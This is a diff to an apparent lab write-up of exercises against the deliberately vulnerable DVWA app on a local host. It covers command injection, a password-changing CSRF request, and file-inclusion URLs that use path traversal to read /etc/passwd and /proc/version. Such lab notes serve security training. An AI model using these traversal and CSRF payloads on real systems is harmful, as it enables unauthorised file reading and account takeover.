@@ -52,8 +52,23 @@ whoami = www-data
 hostname = kali
 ip addr = 192.168.1.62/24
 ls = help, index.php, and source
+ls ../../../../../../ = etc, bin, root, var, usr, and other good directories
 ```
 ## CSRF
 * We can change the password for our user on this tab
 * Using burp we can intercept the request packet to get more information about the GET request
-` GET /DVWA/vulnerabilities/csrf/?password_new=123&password_conf=123&change=change HTTP/1.1 `
+* The request can be used to change the password of a user if they clicked on something that sent this request
+### Results
+``` 
+GET /DVWA/vulnerabilities/csrf/?password_new=123&password_conf=123&change=change HTTP/1.1
+```
+## File Inclusion
+* On this page we can see that the URL says what page is being looked at (ex. "192.168.1.62/DVWA/vulnerabilities/fi/?page=include.php")
+* We can change the "include.php" to any other page we want to look at (ex. file1.php)
+* Let's find a page with some useful information on it
+* We can use the command injection from earlier to find directories of interest
+### Results
+```
+192.168.1.62/DVWA/vulnerabilities/fi/?page=../../../../../../etc/passwd
+192.168.1.62/DVWA/vulnerabilities/fi/?page=../../../../../../proc/version
+```
